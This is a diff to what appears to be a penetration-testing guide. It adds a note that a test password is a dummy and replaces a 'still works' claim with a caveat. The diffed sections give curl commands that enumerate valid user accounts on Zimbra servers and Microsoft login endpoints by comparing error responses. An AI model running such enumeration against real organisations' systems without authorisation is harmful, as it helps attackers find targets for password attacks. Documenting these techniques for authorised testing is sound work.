@@ -504,6 +504,7 @@ curl -sk -X POST "https://TARGET/service/soap/" \
   -H "Content-Type: application/xml" \
   -d '<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><AuthRequest xmlns="urn:zimbraAccount"><account by="name">test@TARGET</account><password>INVALID_SENTINEL_ONLY</password></AuthRequest></soap:Body></soap:Envelope>' \
   | grep -oE 'Code>[^<]+|Text>[^<]+'
+# deliberately wrong — never a real credential; fault-code differential only
 # NoSuchAccountFault = user does not exist
 # authentication failed = user EXISTS (different error code)
 ```
@@ -612,7 +613,7 @@ curl -skI "https://login.microsoftonline.com/${DOMAIN}/v2.0/.well-known/openid-c
 
 **User enumeration — vectors with 2026 hardening status:**
 ```bash
-# ✅ Still works (2026): GetCredentialType timing/response differential
+# Config-dependent — verify differential on a known-valid address before relying on it (Microsoft has hardened some tenants)
 curl -sk -X POST "https://login.microsoftonline.com/common/GetCredentialType" \
   -H "Content-Type: application/json" \
   -d '{"Username":"test@example.com","isOtherIdpSupported":true}' \
